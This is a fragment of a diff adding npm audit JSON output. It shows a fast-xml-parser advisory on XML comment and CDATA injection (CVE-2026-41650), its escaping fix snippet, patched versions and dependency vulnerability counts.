+ this.newLine;\n}\n\n// For CDATA: split on ]]> and rejoin with separate CDATA sections\nif (key === this.options.cdataPropName) {\n    const safeVal = String(val).replace(/]]>/g, ']]]]><![CDATA[>');\n    return this.indentate(level) + `<![CDATA[${safeVal}]]>` + this.newLine;\n}\n```",
+      "reported_by": null,
+      "title": "fast-xml-parser XMLBuilder: XML Comment and CDATA Injection via Unescaped Delimiters",
+      "metadata": null,
+      "cves": ["CVE-2026-41650"],
+      "access": "public",
+      "severity": "moderate",
+      "module_name": "fast-xml-parser",
+      "vulnerable_versions": ">=5.0.0 <5.7.0",
+      "github_advisory_id": "GHSA-gh4j-gqv2-49f6",
+      "recommendation": "Upgrade to version 5.7.0 or later",
+      "patched_versions": ">=5.7.0",
+      "updated": "2026-11-18T00:23:52.000Z",
+      "cvss": {
+        "score": 6.1,
+        "vectorString": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:L/A:N"
+      },
+      "cwe": ["CWE-91"],
+      "url": "https://github.com/advisories/GHSA-gh4j-gqv2-49f6"
+    }
+  },
+  "muted": [],
+  "metadata": {
+    "vulnerabilities": {
+      "info": 0,
+      "low": 1,
+      "moderate": 5,
+      "high": 3,
+      "critical": 0
+    },
+    "dependencies": 722,
+    "devDependencies": 0,
+    "optionalDependencies": 0,
+    "totalDependencies": 722
+  }
+}
